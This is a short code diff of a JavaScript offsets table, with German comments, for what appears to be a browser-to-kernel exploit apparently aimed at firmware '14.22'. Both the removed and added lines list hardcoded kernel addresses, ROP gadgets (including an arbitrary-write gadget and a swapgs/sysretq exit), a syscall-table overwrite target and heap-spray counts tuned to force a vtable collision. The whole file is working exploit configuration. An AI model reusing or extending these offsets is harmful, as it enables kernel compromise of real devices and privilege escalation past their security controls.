@@ -1,21 +1,14 @@
-window.KerlapseOffsets = {
-    // Die verifizierten Adressen aus dem Dump
-    KERNEL_BASE: 0xffffffff80210000n,
-    SYSENT_TABLE: 0xffffffff81093760n, // Ziel: ungenutzter Syscall-Handler
+window.KerOffsets = {
+    // Kernel & ROP Adressen (14.22)
+    POP_RDI_RET: '0xffffffff804c0511',
+    POP_RAX_RET: '0xffffffff80008050',
+    CALL_RAX_RET: '0xffffffff8004e779',
+    SYSCALL_282_HND: '0xffffffff808cebbc',
     
-    // Gadgets
-    POP_RAX: 0xffffffff80498da9n,
-    POP_RBX: 0xffffffff80465641n,
-    POP_RCX: 0xffffffff804993ban,
-    POP_R11: 0xffffffff81e97eb1n,
-    POP_RSP: 0xffffffff8049974an,
+    // Das Ziel für das Null-Byte (Sysent Table)
+    TARGET_WRITE: '0xffffffff81093760', 
     
-    // Arbitrary Write (mov [rbx], rax)
-    ARBITRARY_WRITE: 0xffffffff8048703fn,
-    
-    // Clean Exit (swapgs; sysretq)
-    SWAPGS_SYSRETQ: 0xffffffff8045fd14n,
-    
-    SPRAY_COUNT: 500,
-    ARRAY_ELEMENTS: 96 // 768 Bytes
+    // Heap Spray Parameter
+    SPRAY_COUNT: 300,     // Erhöht von 50, um VTable-Kollision zu erzwingen
+    ARRAY_ELEMENTS: 96    // 96 * 8 Bytes = 768 Bytes (Canvas Context Größe)
 };
